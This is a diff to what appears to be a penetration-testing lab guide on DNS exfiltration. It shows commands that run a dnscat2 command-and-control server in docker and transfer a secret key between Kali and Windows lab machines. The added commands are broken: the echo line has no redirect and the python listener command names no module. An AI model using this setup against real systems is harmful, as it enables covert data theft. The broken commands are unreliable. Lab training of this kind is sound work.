@@ -63,8 +63,14 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
    * `sudo apt install docker.io`
    * `sudo docker run --rm -ti --privileged -p 53:53/udp -e DOMAIN_NAME="your_domain_name" --name dnscat2 arno0x0x/dnscat2`
 
- 
+* Note your secret key and save it to a file on Kali named key.txt
+   * `echo <secret key> key.txt`
 
+* Start up your listener on kali 
+   * `python3 -m 8000`
+
+* Curl the file to your windows machine: 
+   * `curl http://10.0.17.xx:8000/key.txt`
 
 * **KALI VM**: View sessions and interact with session 1:
    * `sessions`
